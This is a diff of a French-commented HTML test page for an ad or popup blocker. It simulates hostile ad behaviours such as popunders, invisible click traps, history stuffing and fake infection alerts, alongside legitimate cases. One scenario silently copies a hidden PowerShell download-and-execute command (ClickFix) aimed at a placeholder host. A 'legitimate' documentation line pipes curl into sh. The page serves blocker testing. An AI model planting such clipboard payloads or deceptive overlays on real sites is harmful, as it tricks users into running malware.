@@ -8,9 +8,11 @@
   à la main (python3 -m http.server dans ce dossier ; les hôtes *.example
   ne résolvent pas, seuls les comportements locaux sont alors visibles).
 
-  Chaque scénario écrit son résultat dans window.__report :
+  Chaque scénario écrit son résultat dans window.__report ; les scénarios
+  « à toucher » sont déclenchés par run.mjs (vrais clics de confiance), les
+  autres partent au chargement.
    1. popunder    : window.open(pub) au premier clic n'importe où (inline)
-   2. redirect    : setTimeout(location = pub) sans geste, après 1,5 s
+   2. redirect    : location = pub sans geste (__t.finale(), en fin de banc)
    3. iframe pub  : <iframe> d'une régie (réseau) + iframe tierce qui tente
                     window.open sans geste (neutralisé dans les sous-cadres)
    4. bannières   : .ad-slot (générique classe), #top-banner (générique id),
@@ -21,13 +23,39 @@
                     « Désactivez votre bloqueur » (contré par +js(set…))
    6. popMagic    : configuration de popunder lue par un script inline
                     (contrée par +js(aopr, popMagic))
+   7. stickers    : collés à l'écran, inconnus des listes (iframe tierce,
+                    lien-image, iframe srcdoc)
+   8. clics synthétiques : a.click() d'un lien détaché en _blank, form
+                    _blank détaché, lien caché cliqué (tab-under)
+   9. tab-under   : fenêtre « contenu » du même site + l'onglet part ailleurs
+  10. pièges à clic : lien invisible plein écran, calque vide sur la vidéo,
+                    iframe tierce invisible étirée sur la page
+  11. historique bourré : 10 × pushState sans geste au chargement
+  12. ClickFix    : commande PowerShell copiée par script, absente de la page
+  13. dialogues   : 6 alertes en boucle au chargement
+  14. notifications, vibrations
+  15. WebSocket vers une régie
+  16. HLS : segments publicitaires dans la liste .m3u8 (+js(m3u-prune))
+  17. IMA : SDK de pub vidéo bloqué → substitut, le lecteur lance la vidéo
+  18. appât anti-bloqueur lu par getComputedStyle (+js(spoof-css))
+  19. pub dans une racine d'ombre FERMÉE
+  Cas légitimes (doivent marcher) : lien externe touché, fenêtre de
+  connexion du même site, lien relayé par FastClick, lien-carte d'un
+  agrégateur, calque de contrôle du lecteur, fond transparent d'un menu
+  au-dessus de la vidéo, commande de documentation copiée, historique sur
+  geste, premières alertes, WebSocket du site.
 -->
 <script src="https://cdn.nyxtest-ads.example/ads.js"></script>
+<script src="https://imasdk.googleapis.com/js/sdkloader/ima3.js"></script>
 <style>
   body { font-family: system-ui, sans-serif; margin: 0; background: #0b0d14; color: #e8e8f0; }
   .box { margin: 12px; padding: 16px; border-radius: 10px; background: #1b1e2b; }
   .ad-slot, #top-banner, [data-ad-unit], .overlay-ad, .sponsor-box { background: #c21; color: #fff; min-height: 40px; }
-  #adblock-wall { position: fixed; inset: 0; background: rgba(0,0,0,.9); color: #fff; font-size: 22px; padding: 40px; }
+  #adblock-wall, #adblock-wall2 { position: fixed; inset: 0; background: rgba(0,0,0,.9); color: #fff; font-size: 22px; padding: 40px; }
+  button { font-size: 16px; padding: 10px 14px; margin: 6px; }
+  .wrap { position: relative; width: 480px; height: 270px; margin: 12px; background: #000; }
+  .wrap video { width: 480px; height: 270px; display: block; background: #111; }
+  .card { position: relative; width: 640px; height: 260px; margin: 12px; background: #223; }
 </style>
 </head>
 <body>
@@ -49,36 +77,72 @@
 <div id="sticker2" style="position:fixed;right:4px;bottom:70px;z-index:99999">
   <a href="https://offers.nyxtest-unknown.example/win"><img width="120" height="90" alt="" src="data:image/gif;base64,R0lGODlhAQABAAAAACw="></a>
 </div>
+<div id="sticker3" style="position:fixed;left:0;bottom:60px;z-index:99999">
+  <iframe srcdoc="<body style='margin:0;background:#c21;color:#fff'>PUB srcdoc</body>" width="300" height="50"></iframe>
+</div>
 <!-- Barre du site, collée elle aussi : doit rester. -->
 <div id="sitebar" style="position:fixed;top:0;right:0;z-index:50;background:#123;color:#fff">
   <a href="https://stream.nyxtest.example/">Accueil</a> · <a href="https://stream.nyxtest.example/series">Séries</a>
 </div>
+
+<div class="box">
+  <button id="btn-aclick">Regarder (clics synthétiques)</button>
+  <button id="btn-tabunder">Regarder en HD (tab-under)</button>
+  <button id="btn-login">Se connecter (fenêtre du site)</button>
+  <button id="btn-clickfix">Je ne suis pas un robot</button>
+  <button id="btn-nav">Saison 2 (historique)</button>
+</div>
+<div class="box">
+  <a id="ext" href="https://docs.nyxtest-partner.example/guide" target="_blank">Guide (lien externe)</a> ·
+  <a id="fc" href="https://docs.nyxtest-partner.example/fastclick" target="_blank">Lien FastClick</a>
+</div>
+<div class="box">Installer l'outil : <code id="doc-cmd">curl -sSf https://sh.nyxtest.example/install | sh</code>
+  <button id="btn-copydoc">Copier</button></div>
+<!-- Lecteur avec calque de contrôle (voisin de la vidéo) : doit rester. -->
+<div id="player2" class="wrap"><video id="video2"></video><div id="ctl" style="position:absolute;inset:0"></div></div>
+<!-- Lecteur visé par un calque piège ajouté par une régie. -->
+<div class="wrap"><video id="video"></video></div>
+<!-- Lien-carte d'un agrégateur : calque de lien vide, légitime. -->
+<div class="card"><h3>Article partenaire</h3>
+  <a id="cardlink" href="https://news.nyxtest-partner.example/article" target="_blank" aria-label="Lire" style="position:absolute;inset:0"></a></div>
+<div id="bait" class="adsbox">&nbsp;</div>
+<div id="shadowhost"></div>
+
 <script>
-  window.__report = { popunder: 'pending', redirect: 'pending', frameOpen: 'pending', wall: false, popMagic: 'pending' };
+  window.__report = {
+    popunder: 'pending', redirect: 'pending', frameOpen: 'pending', wall: false, wall2: false, popMagic: 'pending',
+    trapClicks: 0, ctlClicks: 0, menuClosed: false, playerClicks: 0, clickfixCopied: false, docCopied: false,
+    histStuffed: 0, histAfterNav: 0, notif: 'pending', vibrate: 'pending', wsAd: 0, wsChat: 0,
+    m3uFetch: -1, m3uXhr: -1, ima: 'pending',
+  };
+  var R = window.__report;
+  window.__t = {};
 
   // 6. Bibliothèque de popunder pilotée par une config globale.
   window.popMagic = { url: 'https://pop.nyxtest-ads.example/landing', freq: 1 };
   try {
     var cfg = window.popMagic;
-    window.__report.popMagic = cfg && cfg.url ? 'armed' : 'disarmed';
-  } catch (e) { window.__report.popMagic = 'aborted'; }
+    R.popMagic = cfg && cfg.url ? 'armed' : 'disarmed';
+  } catch (e) { R.popMagic = 'aborted'; }
 
   // 1. Popunder au premier clic.
   document.addEventListener('click', function once() {
     document.removeEventListener('click', once, true);
     var w = window.open('https://pop.nyxtest-ads.example/landing?src=click', '_blank');
-    window.__report.popunder = w ? 'opened' : 'refused';
+    R.popunder = w ? 'opened' : 'refused';
   }, true);
 
-  // 2. Redirection automatique, sans geste.
-  setTimeout(function () {
-    window.__report.redirect = 'attempted';
-    location.href = 'https://redirect.nyxtest-ads.example/r?to=casino';
-  }, 1500);
+  // 2. Redirection automatique, sans geste (lancée en fin de banc).
+  __t.finale = function () {
+    setTimeout(function () {
+      R.redirect = 'attempted';
+      location.href = 'https://redirect.nyxtest-ads.example/r?to=casino';
+    }, 300);
+  };
 
   // 3. Iframe tierce : résultat de son window.open.
   window.addEventListener('message', function (e) {
-    if (e.data && e.data.frameOpen) window.__report.frameOpen = e.data.frameOpen;
+    if (e.data && e.data.frameOpen) R.frameOpen = e.data.frameOpen;
   });
 
   // 4. Bannière insérée tardivement.
@@ -96,8 +160,187 @@
       wall.id = 'adblock-wall';
       wall.textContent = 'Désactivez votre bloqueur de publicités pour continuer.';
       document.body.appendChild(wall);
-      window.__report.wall = true;
+      R.wall = true;
     }
   }, 300);
+
+  // 8. Clics synthétiques pendant le toucher de l'utilisateur.
+  document.getElementById('btn-aclick').addEventListener('click', function () {
+    var a = document.createElement('a');
+    a.href = 'https://pu.nyxtest-unknown.example/aclick';
+    a.target = '_blank';
+    a.click();
+    var a2 = document.createElement('a');
+    a2.href = 'https://pu.nyxtest-unknown.example/dispatch';
+    a2.target = '_blank';
+    a2.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+    var f = document.createElement('form');
+    f.action = 'https://pu.nyxtest-unknown.example/form';
+    f.method = 'get';
+    f.target = '_blank';
+    f.submit();
+    // Lien caché, cliqué par script : l'onglet lui-même part (tab-under).
+    var h = document.createElement('a');
+    h.href = 'https://tu.nyxtest-unknown.example/hidden';
+    h.style.display = 'none';
+    document.body.appendChild(h);
+    h.click();
+    // 14. Vibration de « page infectée ».
+    try { R.vibrate = navigator.vibrate(400) ? 'buzzed' : 'refused'; } catch (e) { R.vibrate = 'refused'; }
+  });
+
+  // 9. Tab-under : « le contenu » s'ouvre dans une fenêtre du même site,
+  // l'onglet part vers une régie inconnue des listes.
+  document.getElementById('btn-tabunder').addEventListener('click', function () {
+    window.open('https://stream.nyxtest.example/episode-43?hd=1', '_blank');
+    setTimeout(function () { location.href = 'https://tu2.nyxtest-unknown.example/lp'; }, 60);
+  });
+
+  // Fenêtre de connexion du même site : légitime.
+  document.getElementById('btn-login').addEventListener('click', function () {
+    window.open('https://stream.nyxtest.example/login', 'login', 'width=400,height=500');
+  });
+
+  // FastClick : le vrai clic est annulé puis relayé par un clic synthétique.
+  var fc = document.getElementById('fc');
+  fc.addEventListener('click', function (e) {
+    if (!e.isTrusted) return;
+    e.preventDefault();
+    setTimeout(function () { fc.click(); }, 0);
+  });
+
+  // 10. Pièges à clic.
+  __t.catcher = function () {
+    var a = document.createElement('a');
+    a.id = 'catcher';
+    a.href = 'https://catch.nyxtest-unknown.example/lp';
+    a.target = '_blank';
+    a.style.cssText = 'position:fixed;left:0;top:0;width:100vw;height:100vh;z-index:2147483647;opacity:0';
+    document.body.appendChild(a);
+  };
+  // Menu ouvert : fond transparent plein écran qui le ferme au toucher
+  // extérieur (légitime, même posé au-dessus de la vidéo).
+  __t.menu = function () {
+    var b = document.createElement('div');
+    b.id = 'backdrop';
+    b.style.cssText = 'position:fixed;inset:0;z-index:1000';
+    b.addEventListener('click', function () { R.menuClosed = true; b.remove(); });
+    document.body.appendChild(b);
+  };
+  __t.uncatch = function () {
+    var a = document.getElementById('catcher');
+    if (a) a.remove();
+  };
+  // Iframe tierce invisible étirée sur toute la page.
+  __t.ghost = function () {
+    var f = document.createElement('iframe');
+    f.id = 'ghostframe';
+    f.src = 'https://frames.nyxtest-unknown.example/ghost.html';
+    f.style.cssText = 'position:fixed;left:0;top:0;width:100vw;height:100vh;opacity:0;z-index:9998;border:0';
+    document.body.appendChild(f);
+  };
+  __t.playerTrap = function () {
+    var v = document.getElementById('video').getBoundingClientRect();
+    var d = document.createElement('div');
+    d.id = 'playertrap';
+    d.style.cssText = 'position:absolute;z-index:99;left:' + (v.left + scrollX) + 'px;top:' + (v.top + scrollY) +
+      'px;width:' + v.width + 'px;height:' + v.height + 'px';
+    d.addEventListener('click', function () {
+      R.trapClicks++;
+      window.open('https://trap.nyxtest-unknown.example/lp', '_blank');
+    });
+    document.body.appendChild(d);
+  };
+  document.getElementById('video').addEventListener('click', function () { R.playerClicks++; });
+  document.getElementById('ctl').addEventListener('click', function () { R.ctlClicks++; });
+
+  // 11. Historique bourré au chargement (sans geste).
+  for (var i = 0; i < 10; i++) history.pushState({ n: i }, '', location.href);
+  R.histStuffed = history.length;
+  document.getElementById('btn-nav').addEventListener('click', function () {
+    history.pushState({ s: 2 }, '', '#saison-2');
+    R.histAfterNav = history.length;
+  });
+
+  // 12. ClickFix / copie de documentation.
+  var copyHit = null;
+  document.addEventListener('copy', function () { if (copyHit) R[copyHit] = true; });
+  document.getElementById('btn-clickfix').addEventListener('click', function () {
+    var t = document.createElement('textarea');
+    t.value = 'powershell -w hidden -nop -c "iex(iwr https://cdn.nyxtest-unknown.example/v.ps1)" # Vérification ✅ 4417';
+    t.style.cssText = 'position:fixed;left:-9999px;top:0';
+    document.body.appendChild(t);
+    t.select();
+    copyHit = 'clickfixCopied';
+    document.execCommand('copy');
+    copyHit = null;
+    t.remove();
+  });
+  document.getElementById('btn-copydoc').addEventListener('click', function () {
+    var r = document.createRange();
+    r.selectNodeContents(document.getElementById('doc-cmd'));
+    var sel = getSelection();
+    sel.removeAllRanges();
+    sel.addRange(r);
+    copyHit = 'docCopied';
+    document.execCommand('copy');
+    copyHit = null;
+    sel.removeAllRanges();
+  });
+
+  // 13. Dialogues en boucle (« votre téléphone est infecté »).
+  setTimeout(function () {
+    for (var k = 0; k < 6; k++) alert('Votre téléphone est infecté (' + (k + 1) + '/6)');
+  }, 200);
+
+  // 14. Notifications.
+  try {
+    Notification.requestPermission().then(function (p) { R.notif = p; }, function () { R.notif = 'error'; });
+  } catch (e) { R.notif = 'absent'; }
+
+  // 15. WebSocket : régie, et messagerie du site.
+  try {
+    var wsa = new WebSocket('wss://ws.nyxtest-ads.example/feed');
+    wsa.onmessage = function () { R.wsAd++; };
+    var wsc = new WebSocket('wss://chat.stream.nyxtest.example/ws');
+    wsc.onmessage = function () { R.wsChat++; };
+  } catch (e) { }
+
+  // 16. HLS : segments publicitaires (fetch et XHR).
+  var adSegs = function (text) { return (text.match(/ad\d+\.ts/g) || []).length; };
+  fetch('https://stream.nyxtest.example/live.m3u8').then(function (r) { return r.text(); })
+    .then(function (t) { R.m3uFetch = adSegs(t); }, function () { R.m3uFetch = -2; });
+  var x = new XMLHttpRequest();
+  x.open('GET', 'https://stream.nyxtest.example/live.m3u8');
+  x.onload = function () { R.m3uXhr = adSegs(x.responseText); };
+  x.send();
+
+  // 17. Lecteur IMA : pub avant la vidéo.
+  (function () {
+    var ima = window.google && window.google.ima;
+    if (!ima) { R.ima = 'stuck'; return; }
+    var loader = new ima.AdsLoader(new ima.AdDisplayContainer(document.getElementById('player')));
+    loader.addEventListener(ima.AdsManagerLoadedEvent.Type.ADS_MANAGER_LOADED, function () { R.ima = 'ad'; });
+    loader.addEventListener(ima.AdErrorEvent.Type.AD_ERROR, function () { R.ima = 'content'; });
+    loader.requestAds(new ima.AdsRequest());
+  })();
+
+  // 18. Appât anti-bloqueur lu par getComputedStyle.
+  setTimeout(function () {
+    if (getComputedStyle(document.getElementById('bait')).display === 'none') {
+      var w2 = document.createElement('div');
+      w2.id = 'adblock-wall2';
+      w2.textContent = 'Bloqueur détecté (appât).';
+      document.body.appendChild(w2);
+      R.wall2 = true;
+    }
+  }, 900);
+
+  // 19. Pub dans une racine d'ombre fermée.
+  (function () {
+    var root = document.getElementById('shadowhost').attachShadow({ mode: 'closed' });
+    root.innerHTML = '<div class="ad-slot">PUB (racine d\'ombre fermée)</div>';
+    window.__shadowAd = root.firstChild;
+  })();
 </script>
 </body></html>
